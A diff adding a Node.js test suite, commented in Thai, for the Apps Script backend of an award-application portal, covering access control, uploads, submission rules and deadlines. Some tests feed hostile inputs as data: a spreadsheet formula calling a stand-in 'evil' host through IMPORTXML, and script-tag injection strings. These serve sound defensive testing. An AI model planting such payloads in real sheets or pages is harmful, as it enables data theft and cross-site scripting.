@@ -1,0 +1,361 @@
+// ทดสอบโค้ดฝั่งเซิร์ฟเวอร์ (Api.gs, Store.gs, Settings.gs, Code.gs) บน Google Sheet/Drive จำลอง
+// ไม่แตะข้อมูลจริง — รันด้วย npm test
+import { test } from 'node:test';
+import assert from 'node:assert/strict';
+import { makeGas } from './gas-fake.mjs';
+
+const EMAIL = 'Owner@Example.com';
+const PDF = Buffer.from('%PDF-1.4 test file').toString('base64');
+
+function fresh(opts) {
+  const g = makeGas(opts);
+  g.ctx.setup();
+  return g;
+}
+const throws = (fn, re) => assert.throws(fn, (e) => { assert.match(e.message, re); return true; });
+
+/** ใบสมัครประเภท annual ที่กรอกครบ พร้อมส่ง */
+function fullAnnual(g, email = EMAIL) {
+  const { id } = g.call('apiCreateApp', email, 'annual');
+  const data = {
+    applicant: {
+      productType: 'food', name: 'วิสาหกิจชุมชนทดสอบ', chairman: 'นายก', address: '1 ม.1', province: 'นนทบุรี',
+      siteLicense: '12-1-1', establishedDate: '2010-01-01', productName: 'น้ำพริก', productRegNo: '12-1-1-1', coordinator: 'นางข', phone: '0811111111'
+    },
+    answers: { '1.1': { choice: 'community' }, '2.1': { pct: '96' }, '3.2': { choice: 'ok' }, '4.6': { choice: 'balance' } },
+    consent: true
+  };
+  for (const slot of ['1.1a', '1.2a', '1.2b', '1.2c', '1.3a', '1.4a', '1.5a', '1.6a']) {
+    g.call('apiUpload', email, id, slot, slot + '.pdf', 'application/pdf', PDF);
+  }
+  return { id, data };
+}
+
+test('setup สร้างแท็บ หัวตาราง ค่าตั้งต้น และโฟลเดอร์ — รันซ้ำไม่ลบข้อมูล', () => {
+  const g = fresh();
+  for (const n of ['ใบสมัคร', 'ไฟล์แนบ', 'ตั้งค่า', 'เนื้อหาเว็บ']) assert.ok(g.sheets.get(n), n);
+  assert.equal(g.sheets.get('ใบสมัคร').rows[0][0], 'เลขคำขอ');
+  assert.ok(g.props.get('ROOT_FOLDER_ID'));
+  g.call('apiCreateApp', EMAIL, 'annual');
+  const folder = g.props.get('ROOT_FOLDER_ID');
+  g.ctx.setup();
+  assert.equal(g.sheets.get('ใบสมัคร').getLastRow(), 2);
+  assert.equal(g.props.get('ROOT_FOLDER_ID'), folder);
+  assert.equal(g.sheets.get('ตั้งค่า').getLastRow(), g.ctx.DEFAULT_SETTINGS.length + 1);
+});
+
+test('อีเมล: ตรวจรูปแบบ และไม่สนตัวพิมพ์เล็ก/ใหญ่หรือช่องว่าง', () => {
+  const g = fresh();
+  for (const bad of ['', 'abc', 'a@b', 'a b@c.com', null]) throws(() => g.call('apiLogin', bad), /รูปแบบอีเมล/);
+  const r = g.call('apiLogin', '  OWNER@example.COM ');
+  assert.equal(r.email, 'owner@example.com');
+  assert.deepEqual(r.apps, []);
+});
+
+test('อีเมลเดียวยื่นได้หลายคำขอ เลขคำขอเรียงตามประเภท', () => {
+  const g = fresh();
+  assert.equal(g.call('apiCreateApp', EMAIL, 'annual').id, 'QA70-A-0001');
+  assert.equal(g.call('apiCreateApp', EMAIL, 'annual').id, 'QA70-A-0002');
+  assert.equal(g.call('apiCreateApp', 'other@x.com', 'best').id, 'QA70-B-0001');
+  assert.equal(g.call('apiCreateApp', EMAIL, 'product').id, 'QA70-P-0001');
+  throws(() => g.call('apiCreateApp', EMAIL, 'nope'), /ไม่พบประเภทรางวัล/);
+  const list = g.call('apiLogin', 'owner@example.com').apps.map((a) => a.id).sort();
+  assert.deepEqual(list, ['QA70-A-0001', 'QA70-A-0002', 'QA70-P-0001']);
+  assert.equal(g.call('apiLogin', 'other@x.com').apps.length, 1);
+});
+
+test('อีเมลอื่นเปิด/แก้/ส่ง/แนบ/ลบ คำขอที่ไม่ใช่ของตัวเองไม่ได้', () => {
+  const g = fresh();
+  const { id } = g.call('apiCreateApp', EMAIL, 'annual');
+  const up = g.call('apiUpload', EMAIL, id, '1.1a', 'a.pdf', 'application/pdf', PDF);
+  const bad = 'intruder@x.com';
+  throws(() => g.call('apiGetApp', bad, id), /ไม่พบคำขอ/);
+  throws(() => g.call('apiSaveApp', bad, id, { applicant: { name: 'x' } }), /ไม่พบคำขอ/);
+  throws(() => g.call('apiSubmit', bad, id, {}), /ไม่พบคำขอ/);
+  throws(() => g.call('apiUpload', bad, id, '1.1a', 'a.pdf', 'application/pdf', PDF), /ไม่พบคำขอ/);
+  throws(() => g.call('apiDeleteFile', bad, id, up.file.id), /ไม่พบคำขอ/);
+  throws(() => g.call('apiGetApp', EMAIL, 'QA70-A-9999'), /ไม่พบคำขอ/);
+  // ลบไฟล์ของคำขออื่นผ่านคำขอตัวเองไม่ได้
+  const mine = g.call('apiCreateApp', bad, 'annual').id;
+  throws(() => g.call('apiDeleteFile', bad, mine, up.file.id), /ไม่พบไฟล์/);
+  assert.equal(g.drive.files.get(up.file.id).trashed, false);
+});
+
+test('บันทึกร่าง: เก็บข้อมูล คำนวณคะแนน และกรองข้อมูลแปลกปลอม', () => {
+  const g = fresh();
+  const { id } = g.call('apiCreateApp', EMAIL, 'annual');
+  g.call('apiSaveApp', EMAIL, id, {
+    applicant: { productType: 'food', name: 'กลุ่ม A', email: 'hacker@x.com', status: 'ส่งแล้ว' },
+    answers: {
+      '2.1': { pct: '96' }, '3.2': { choice: 'ok' }, '3.4': { checks: ['std_th', 'std_th', 'bogus', 'award_intl'] },
+      '9.9': { choice: 'x' }, '3.1': { choice: 'notAnOption', evil: '<script>' }
+    }
+  });
+  const row = g.sheets.get('ใบสมัคร').objects()[0];
+  assert.equal(row['อีเมล'], 'owner@example.com');
+  assert.equal(row['สถานะ'], 'ร่าง');
+  assert.equal(row['ชื่อสถานประกอบการ'], 'กลุ่ม A');
+  assert.equal(row['ประเภทผลิตภัณฑ์'], 'อาหาร');
+  assert.equal(row['คะแนนประเมินตนเอง (ต่ำสุด)'], 11 + 4 + 3);
+  assert.equal(row['คะแนนประเมินตนเอง (สูงสุด)'], 12 + 4 + 3);
+  const got = g.call('apiGetApp', EMAIL, id);
+  assert.equal(got.data.applicant.email, undefined);
+  assert.deepEqual(got.data.answers['3.4'].checks, ['std_th', 'award_intl']);
+  assert.equal(got.data.answers['9.9'], undefined);
+  assert.deepEqual(got.data.answers['3.1'], {});
+});
+
+test('กันสูตรใน Sheet (formula injection)', () => {
+  const g = fresh();
+  const { id } = g.call('apiCreateApp', EMAIL, 'annual');
+  g.call('apiSaveApp', EMAIL, id, { applicant: { name: '=IMPORTXML("http://evil","//a")', chairman: '+1', phone: '-02', address: '@x' }, answers: {} });
+  g.call('apiUpload', EMAIL, id, '1.1a', '=HYPERLINK("x").pdf', 'application/pdf', PDF);
+  assert.equal(g.sheets.get('ใบสมัคร').formulas || 0, 0);
+  assert.equal(g.sheets.get('ไฟล์แนบ').formulas || 0, 0);
+  assert.equal(g.sheets.get('ใบสมัคร').objects()[0]['ชื่อสถานประกอบการ'], '=IMPORTXML("http://evil","//a")');
+});
+
+test('ข้อความยาวถูกตัด และข้อมูลใหญ่เกินเซลล์ถูกปฏิเสธ', () => {
+  const g = fresh();
+  const { id } = g.call('apiCreateApp', EMAIL, 'best');
+  g.call('apiSaveApp', EMAIL, id, { applicant: { name: 'ก'.repeat(2000) }, answers: { '12': { countries: 'x'.repeat(5000) } } });
+  const got = g.call('apiGetApp', EMAIL, id);
+  assert.equal(got.data.applicant.name.length, 500);
+  assert.equal(got.data.answers['12'].countries.length, 300);
+  // ข้อมูลทั้งหมดยังต้องไม่เกินขีดจำกัดเซลล์
+  assert.ok(g.sheets.get('ใบสมัคร').objects()[0]['ข้อมูลทั้งหมด (JSON)'].length < 45000);
+  // คีย์ที่ไม่ใช่ของข้อนั้นถูกทิ้ง
+  g.call('apiSaveApp', EMAIL, id, { applicant: {}, answers: { '12': { countries: 'TH', price: 'x'.repeat(300), pct: '1' } } });
+  assert.deepEqual(g.call('apiGetApp', EMAIL, id).data.answers['12'], { countries: 'TH' });
+  // ถ้าเกินขีดจำกัด ต้องปฏิเสธ ไม่เขียนข้อมูลที่ถูกตัดลงเซลล์
+  g.ctx.MAX_JSON_CHARS = 100;
+  throws(() => g.call('apiSaveApp', EMAIL, id, { applicant: { name: 'ก'.repeat(200) }, answers: {} }), /ยาวเกินกำหนด/);
+  assert.equal(g.call('apiGetApp', EMAIL, id).data.answers['12'].countries, 'TH');
+});
+
+test('ข้อมูลสูงสุดที่ฟอร์มกรอกได้ ยังไม่เกินขีดจำกัดเซลล์', () => {
+  for (const award of ['annual', 'best', 'product']) {
+    const g = fresh();
+    const { id } = g.call('apiCreateApp', EMAIL, award);
+    const aw = g.ctx.QA_AWARDS[award];
+    const answers = {};
+    const long = 'ข'.repeat(300);
+    for (const sec of aw.sections) for (const it of sec.items) {
+      const a = { choice: (it.options || it.levels || [{ id: '' }])[0].id, checks: (it.options || []).map((o) => o.id), pct: long };
+      for (const f of (it.fields || []).concat((it.calc && it.calc.inputs) || [])) a[f.key] = long;
+      answers[it.id] = a;
+    }
+    const applicant = Object.fromEntries(['name', 'nameEn', 'chairman', 'address', 'province', 'siteLicense', 'establishedDate', 'productName', 'productRegNo', 'coordinator', 'phone'].map((k) => [k, 'ค'.repeat(500)]));
+    g.call('apiSaveApp', EMAIL, id, { applicant, answers });
+    assert.ok(g.sheets.get('ใบสมัคร').objects()[0]['ข้อมูลทั้งหมด (JSON)'].length < 45000, award);
+  }
+});
+
+test('อัปโหลดไฟล์: ตรวจชนิด ขนาด ช่อง และเก็บในโฟลเดอร์ของคำขอ', () => {
+  const g = fresh();
+  const { id } = g.call('apiCreateApp', EMAIL, 'annual');
+  throws(() => g.call('apiUpload', EMAIL, id, '1.1a', 'a.exe', 'application/x-msdownload', PDF), /PDF, JPG หรือ PNG/);
+  throws(() => g.call('apiUpload', EMAIL, id, 'zz', 'a.pdf', 'application/pdf', PDF), /ไม่พบช่อง/);
+  throws(() => g.call('apiUpload', EMAIL, id, '1.1a', 'a.pdf', 'application/pdf', ''), /ว่างเปล่า/);
+  const big = Buffer.alloc(10 * 1024 * 1024 + 1).toString('base64');
+  throws(() => g.call('apiUpload', EMAIL, id, '1.1a', 'big.pdf', 'application/pdf', big), /10 MB/);
+  const r1 = g.call('apiUpload', EMAIL, id, '1.1a', 'หนังสือ/รับรอง.pdf', 'application/pdf', PDF);
+  const r2 = g.call('apiUpload', EMAIL, id, '1.1a', 'b.jpg', 'image/jpeg', PDF);
+  assert.equal(r1.file.name, 'หนังสือ_รับรอง.pdf');
+  const app = g.call('apiGetApp', EMAIL, id);
+  assert.equal(app.files['1.1a'].length, 2);
+  const row = g.sheets.get('ใบสมัคร').objects()[0];
+  assert.equal(row['จำนวนไฟล์'], 2);
+  assert.match(row['โฟลเดอร์ไฟล์'], /folders\//);
+  // ไฟล์ทั้งสองอยู่ในโฟลเดอร์เดียวกันของคำขอ
+  const folders = [...g.drive.folders.values()].filter((f) => f.files.length);
+  assert.equal(folders.length, 1);
+  assert.match(folders[0].name, /^QA70-A-0001/);
+  g.call('apiDeleteFile', EMAIL, id, r2.file.id);
+  assert.equal(g.drive.files.get(r2.file.id).trashed, true);
+  assert.equal(g.call('apiGetApp', EMAIL, id).files['1.1a'].length, 1);
+  assert.equal(g.sheets.get('ใบสมัคร').objects()[0]['จำนวนไฟล์'], 1);
+  assert.equal(g.sheets.get('ไฟล์แนบ').objects().find((f) => f.fileId === r2.file.id)['สถานะ'], 'ลบแล้ว');
+});
+
+test('บันทึกร่างหลังอัปโหลด ไม่ทำให้ข้อมูลไฟล์/โฟลเดอร์หาย', () => {
+  const g = fresh();
+  const { id } = g.call('apiCreateApp', EMAIL, 'annual');
+  g.call('apiUpload', EMAIL, id, '1.1a', 'a.pdf', 'application/pdf', PDF);
+  g.call('apiSaveApp', EMAIL, id, { applicant: { name: 'X' }, answers: {} });
+  const row = g.sheets.get('ใบสมัคร').objects()[0];
+  assert.equal(row['จำนวนไฟล์'], 1);
+  assert.match(row['โฟลเดอร์ไฟล์'], /folders\//);
+  g.call('apiUpload', EMAIL, id, '1.2a', 'b.pdf', 'application/pdf', PDF);
+  assert.equal(g.sheets.get('ใบสมัคร').objects()[0]['ชื่อสถานประกอบการ'], 'X');
+  assert.equal([...g.drive.folders.values()].filter((f) => f.files.length).length, 1);
+});
+
+test('ส่งใบสมัคร: ตรวจความครบถ้วนทุกขั้นก่อนรับ', () => {
+  const g = fresh();
+  const { id, data } = fullAnnual(g);
+  throws(() => g.call('apiSubmit', EMAIL, id, { ...data, applicant: { ...data.applicant, phone: '' } }), /ข้อมูลผู้สมัครยังไม่ครบ/);
+  throws(() => g.call('apiSubmit', EMAIL, id, { ...data, applicant: { ...data.applicant, productType: 'herb' } }), /ข้อมูลผู้สมัครยังไม่ครบ/);
+  throws(() => g.call('apiSubmit', EMAIL, id, { ...data, consent: false }), /รับรองข้อมูล/);
+  throws(() => g.call('apiSubmit', EMAIL, id, { ...data, answers: {} }), /คุณสมบัติเบื้องต้นยังไม่ครบ: ข้อ 1.1/);
+  // ยังเป็นร่างหลังส่งไม่ผ่าน
+  assert.equal(g.sheets.get('ใบสมัคร').objects()[0]['สถานะ'], 'ร่าง');
+  assert.equal(g.mails.length, 0);
+});
+
+test('ส่งใบสมัครสำเร็จ: ล็อกคำขอ ส่งอีเมลผู้สมัครและผู้ดูแล', () => {
+  const g = fresh();
+  g.setSetting('adminEmails', 'admin1@x.com, admin2@x.com');
+  const { id, data } = fullAnnual(g);
+  const r = g.call('apiSubmit', EMAIL, id, data);
+  assert.equal(r.scoreLo, 11 + 4 + 3 + 2);
+  const row = g.sheets.get('ใบสมัคร').objects()[0];
+  assert.equal(row['สถานะ'], 'ส่งแล้ว');
+  assert.ok(row['ส่งเมื่อ']);
+  assert.equal(row['คุณสมบัติ (ผ่าน/ทั้งหมด)'], '6/6');
+  assert.equal(g.mails.length, 2);
+  assert.equal(g.mails[0].to, 'owner@example.com');
+  assert.match(g.mails[0].subject, /QA70-A-0001/);
+  assert.match(g.mails[0].body, /วิสาหกิจชุมชนทดสอบ/);
+  assert.equal(g.mails[1].to, 'admin1@x.com,admin2@x.com');
+  // หลังส่งแก้ไขอะไรไม่ได้
+  throws(() => g.call('apiSaveApp', EMAIL, id, data), /ส่งแล้ว/);
+  throws(() => g.call('apiSubmit', EMAIL, id, data), /ส่งแล้ว/);
+  throws(() => g.call('apiUpload', EMAIL, id, '3.1a', 'a.pdf', 'application/pdf', PDF), /ส่งแล้ว/);
+  const fid = g.call('apiGetApp', EMAIL, id).files['1.1a'][0].id;
+  throws(() => g.call('apiDeleteFile', EMAIL, id, fid), /ส่งแล้ว/);
+  assert.equal(g.call('apiLogin', EMAIL).apps[0].status, 'ส่งแล้ว');
+});
+
+test('ส่งอีเมลไม่สำเร็จ (โควตาหมด) ใบสมัครยังถูกรับ', () => {
+  const g = fresh({ mailFails: true });
+  const { id, data } = fullAnnual(g);
+  g.call('apiSubmit', EMAIL, id, data);
+  assert.equal(g.sheets.get('ใบสมัคร').objects()[0]['สถานะ'], 'ส่งแล้ว');
+});
+
+test('ข้อที่ตัดสิทธิ์และไฟล์จำเป็นในข้อคะแนน (Best of the best)', () => {
+  const g = fresh();
+  const { id } = g.call('apiCreateApp', EMAIL, 'best');
+  for (const s of ['1a', '2a', '3a', '4a', '4b', '5a', '6a']) g.call('apiUpload', EMAIL, id, s, s + '.pdf', 'application/pdf', PDF);
+  const ap = { productType: 'cosmetic', name: 'n', chairman: 'c', address: 'a', province: 'p', siteLicense: 's', establishedDate: '2000-01-01', productName: 'x', productRegNo: 'r', coordinator: 'c', phone: '1' };
+  const base = { applicant: ap, consent: true };
+  throws(() => g.call('apiSubmit', EMAIL, id, { ...base, answers: { '1': { choice: 'sme' }, '6': { choice: 'case' } } }), /ตัดสิทธิ์: ข้อ 6/);
+  throws(() => g.call('apiSubmit', EMAIL, id, { ...base, answers: { '1': { choice: 'sme' }, '5': { date: '2026-06-01' } } }), /ตัดสิทธิ์: ข้อ 5/);
+  const ok = g.call('apiSubmit', EMAIL, id, { ...base, answers: { '1': { choice: 'sme' }, '4': { choice: 'good' }, '5': { date: '2010-01-01' }, '6': { choice: 'clean' } } });
+  assert.deepEqual([ok.scoreLo, ok.scoreHi], [6 + 10 + 10, 10 + 10 + 10]);
+});
+
+test('ผลิตภัณฑ์ดีเด่น: ฉลากไม่ถูกต้อง (3.2) ถูกตัดสิทธิ์', () => {
+  const g = fresh();
+  const { id } = g.call('apiCreateApp', EMAIL, 'product');
+  for (const s of ['1.1a', '1.1b', '1.2a', '1.3a', '1.4a', '3.1a', '3.2a', '3.3a']) g.call('apiUpload', EMAIL, id, s, s + '.pdf', 'application/pdf', PDF);
+  const ap = { productType: 'hazard', name: 'n', chairman: 'c', address: 'a', province: 'p', siteLicense: 's', establishedDate: '2000-01-01', productName: 'x', productRegNo: 'r', coordinator: 'c', phone: '1' };
+  throws(() => g.call('apiSubmit', EMAIL, id, { applicant: ap, consent: true, answers: { '3.1': { choice: 'community' }, '3.2': { choice: 'bad' } } }), /ข้อ 3.2/);
+  const r = g.call('apiSubmit', EMAIL, id, { applicant: ap, consent: true, answers: { '3.1': { choice: 'community' }, '3.2': { choice: 'ok' }, '3.14': { price: 100, qty: 5000 } } });
+  assert.equal(r.scoreLo, 3);
+});
+
+test('ปิดรับสมัคร / หมดเขต: สร้างและส่งไม่ได้ แต่ยังดูคำขอเดิมได้', () => {
+  const g = fresh();
+  const { id, data } = fullAnnual(g);
+  g.setSetting('isOpen', 'FALSE');
+  throws(() => g.call('apiCreateApp', EMAIL, 'annual'), /ปิดรับสมัคร/);
+  throws(() => g.call('apiSubmit', EMAIL, id, data), /ปิดรับสมัคร/);
+  assert.equal(g.call('apiLogin', EMAIL).window.open, false);
+  assert.equal(g.call('apiGetApp', EMAIL, id).id, id);
+  g.setSetting('isOpen', 'TRUE');
+  g.setSetting('closeDate', '2000-01-01');
+  throws(() => g.call('apiSubmit', EMAIL, id, data), /หมดเขต/);
+  // วันปิดรับคือวันนี้ ยังส่งได้ถึง 23:59
+  const t = new Date(), pad = (n) => String(n).padStart(2, '0');
+  g.setSetting('closeDate', `${pad(t.getDate())}/${pad(t.getMonth() + 1)}/${t.getFullYear() + 543}`);
+  assert.equal(g.call('apiLogin', EMAIL).window.open, true);
+  g.setSetting('closeDate', '2999-12-31');
+  assert.equal(g.call('apiSubmit', EMAIL, id, data).scoreLo > 0, true);
+});
+
+test('วันเปิดรับสมัครใช้เป็นวันอ้างอิงนับอายุกิจการ', () => {
+  const g = fresh();
+  g.setSetting('openDate', '2027-01-01');
+  const { id } = g.call('apiCreateApp', EMAIL, 'annual');
+  g.call('apiSaveApp', EMAIL, id, { applicant: { establishedDate: '2017-01-01' }, answers: {} });
+  assert.equal(g.sheets.get('ใบสมัคร').objects()[0]['คะแนนประเมินตนเอง (ต่ำสุด)'], 3);
+  g.call('apiSaveApp', EMAIL, id, { applicant: { establishedDate: '2017-01-02' }, answers: {} });
+  assert.equal(g.sheets.get('ใบสมัคร').objects()[0]['คะแนนประเมินตนเอง (ต่ำสุด)'], 1);
+});
+
+test('ระบบกำลังล็อก: ตอบข้อความให้ลองใหม่ ไม่เขียนทับข้อมูล', () => {
+  const g = fresh();
+  const { id } = g.call('apiCreateApp', EMAIL, 'annual');
+  g.lockState.busy = true;
+  throws(() => g.call('apiSaveApp', EMAIL, id, { applicant: { name: 'X' } }), /ลองใหม่/);
+  g.lockState.busy = false;
+  assert.equal(g.sheets.get('ใบสมัคร').objects()[0]['ชื่อสถานประกอบการ'], '');
+});
+
+test('หน้าเว็บ: boot data ปลอดภัยต่อการฝังใน <script> และใช้ค่าจาก Sheet', () => {
+  const g = fresh();
+  g.setSetting('heroTitle', '</script><script>alert(1)</script>');
+  g.ctx.settingsCache_ = null;
+  const json = g.ctx.safeJson_(g.ctx.bootData_('apply'));
+  assert.ok(!json.includes('</script>'));
+  const boot = JSON.parse(json);
+  assert.equal(boot.page, 'apply');
+  assert.equal(boot.settings.heroTitle, '</script><script>alert(1)</script>');
+  assert.equal(boot.awards.length, 3);
+  assert.equal(boot.settings.adminEmails, undefined, 'ห้ามส่งอีเมลผู้ดูแลไปหน้าเว็บ');
+  assert.ok(boot.content.faq.length > 0);
+  // ข้อความในแท็บเนื้อหาเว็บที่ตั้ง แสดง = FALSE ต้องถูกซ่อน
+  const ct = g.sheets.get('เนื้อหาเว็บ');
+  ct.set(2, 6, 'FALSE');
+  g.ctx.settingsCache_ = null;
+  assert.equal(g.ctx.bootData_('home').content.news.length, 0);
+});
+
+test('include() ประกอบหน้าเว็บได้ครบทุกไฟล์', () => {
+  const g = fresh();
+  for (const n of ['css', 'js_core', 'js_landing', 'js_portal', 'js_form']) assert.ok(g.ctx.include(n).length > 100, n);
+});
+
+test('เมนูทดสอบระบบ: ผ่านทุกข้อ และลบข้อมูลทดสอบทิ้งหมด โดยไม่ยุ่งกับข้อมูลผู้สมัครจริง', () => {
+  const g = fresh();
+  g.setSetting('adminEmails', 'admin@x.com');
+  const real = fullAnnual(g, 'real@applicant.com');
+  const before = JSON.stringify(g.sheets.get('ใบสมัคร').objects());
+  const filesBefore = g.sheets.get('ไฟล์แนบ').getLastRow();
+  g.ctx.settingsCache_ = null;
+  const lines = g.ctx.selfTest_();
+  assert.ok(lines.every((l) => !l.startsWith('✗')), lines.join('\n'));
+  assert.ok(lines.some((l) => l.includes('ลบ 3 คำขอ')), lines.join('\n'));
+  assert.equal(JSON.stringify(g.sheets.get('ใบสมัคร').objects()), before);
+  assert.equal(g.sheets.get('ไฟล์แนบ').getLastRow(), filesBefore);
+  assert.equal(g.mails.length, 0, 'ห้ามส่งอีเมลระหว่างทดสอบ');
+  // เลขคำขอถัดไปยังต่อจากของจริง
+  assert.equal(g.call('apiCreateApp', 'real@applicant.com', 'annual').id, 'QA70-A-0002');
+  assert.equal(g.call('apiCreateApp', 'real@applicant.com', 'best').id, 'QA70-B-0001');
+  assert.equal(real.id, 'QA70-A-0001');
+});
+
+test('วันที่ในตั้งค่า: รับทั้ง ค.ศ. และ พ.ศ. ค่าผิดรูปแบบให้ปิดรับไว้ก่อน', () => {
+  const g = fresh();
+  const p = (v) => { const d = g.ctx.parseSettingDate_(v); return d ? [d.getFullYear(), d.getMonth() + 1, d.getDate()] : d; };
+  assert.deepEqual(p('2027-03-31'), [2027, 3, 31]);
+  assert.deepEqual(p('31/03/2570'), [2027, 3, 31]);
+  assert.deepEqual(p('31/3/2027'), [2027, 3, 31]);
+  assert.equal(p(''), undefined);
+  assert.equal(p('31/02/2570'), null);
+  assert.equal(p('มีนาคม'), null);
+  g.setSetting('closeDate', '01/01/2543');
+  throws(() => g.call('apiCreateApp', EMAIL, 'annual'), /หมดเขต/);
+  g.setSetting('closeDate', '31 มี.ค. 70');
+  throws(() => g.call('apiCreateApp', EMAIL, 'annual'), /วันปิดรับสมัครไม่ถูกต้อง/);
+});
+
+test('เมนูทดสอบระบบ: แจ้งปัญหาเมื่อตั้งค่าวันที่ผิดรูปแบบ', () => {
+  const g = fresh();
+  g.setSetting('closeDate', '31 ธ.ค. 69');
+  g.ctx.settingsCache_ = null;
+  const lines = g.ctx.selfTest_();
+  assert.ok(lines.some((l) => l.startsWith('✗ ค่าตั้งค่า')), lines.join('\n'));
+});
